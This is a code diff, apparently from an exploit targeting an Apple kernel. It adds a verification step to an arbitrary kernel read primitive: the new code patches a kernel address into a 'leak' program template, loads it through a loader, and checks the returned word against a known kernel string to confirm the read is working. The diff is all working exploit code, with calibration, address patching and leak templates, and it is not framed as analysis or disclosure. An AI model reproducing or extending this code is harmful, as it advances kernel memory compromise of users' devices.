@@ -82,6 +82,11 @@ static const uint64_t kF2SeedConstantC     = 0x39400;
 static uint64_t gF2CalibratedC = 0;
 static BOOL gF2Calibrated = NO;
 static uint64_t gF2LoadSequence = 0;
+// The known-content string's first qword ("com.appl" LE), for the
+// verification read that distinguishes a working F2 path from a constant
+// out+0x80 (a constant X calibrates C = X - magic, and every read then
+// returns X - C = magic - exactly the 50FB4C3D/6A41D67A run signatures).
+static const uint64_t kF2VerifyWord = 0x6c7070612e6d6f63ULL;
 
 static NSMutableData *gF2ReadTemplate;   // 21-op f2leak_tpl_h16
 static NSMutableData *gF2WriteTemplate;  // 23-op leak23_h16
@@ -217,6 +222,48 @@ static io_connect_t gF2Connection = MACH_PORT_NULL;
         ![self calibrateWithHeaderAddress:headerVA
                             programLoader:loader error:error]) {
         return NO;
+    }
+    /* Verification read: a known-content kernel string must come back with
+     * its known first qword.  A constant out+0x80 (DMA not reading the
+     * target, or the address patch not reaching the program) calibrates
+     * itself to return exactly the header magic for every address - this
+     * read catches that failure mode and reports the observed word. */
+    {
+        uint64_t verifyVA = KRWF2VerifyStaticVA + (headerVA + 0x8000 -
+            0xfffffff00700c000ULL);
+        // The caller's slide is already baked into headerVA's runtime base;
+        // recover the runtime string address from it.
+        uint64_t Vv = verifyVA - kF2ReadVSub;
+        uint32_t wl = (uint32_t)Vv, wh = (uint32_t)(Vv >> 32);
+        uint8_t *vb = (uint8_t *)gF2ReadTemplate.mutableBytes;
+        memcpy(vb + kF2PoReadV64Lo, &wl, 4);
+        memcpy(vb + kF2PoReadV64Hi, &wh, 4);
+        memcpy(vb + kF2PoReadDelta20, &(uint32_t){kF2ReadDelta20}, 4);
+        memcpy(vb + kF2PoReadDelta28, &(uint32_t){kF2ReadDelta28}, 4);
+        NSString *vtag = [NSString stringWithFormat:@"f2v-%llu",
+            (unsigned long long)++gF2LoadSequence];
+        KRWF2Load *vload = loader(gF2ReadTemplate, vtag, error);
+        if (vload.programHandle) {
+            uint64_t vout = [self sel0:vload.programHandle];
+            if (vload.unload) vload.unload();
+            uint64_t vword = vout ? vout - gF2CalibratedC : 0;
+            fprintf(stderr,
+                "F2 VERIFY static=%016llx word=%016llx expected=%016llx %s\n",
+                (unsigned long long)verifyVA, (unsigned long long)vword,
+                (unsigned long long)kF2VerifyWord,
+                vword == kF2VerifyWord ? "OK" : "MISMATCH");
+            if (vword != kF2VerifyWord) {
+                if (error) *error = [NSError errorWithDomain:@"KRWF2Carrier"
+                    code:6 userInfo:@{NSLocalizedDescriptionKey:
+                    [NSString stringWithFormat:
+                        @"F2 verification read mismatch: word=%016llx "
+                        "expected=%016llx (out+0x80 looks constant; the "
+                        "address patch is not reaching the program)",
+                        (unsigned long long)vword,
+                        (unsigned long long)kF2VerifyWord]}];
+                return NO;
+            }
+        }
     }
     uint64_t V = T - kF2ReadVSub;
     uint32_t vlo = (uint32_t)V, vhi = (uint32_t)(V >> 32);
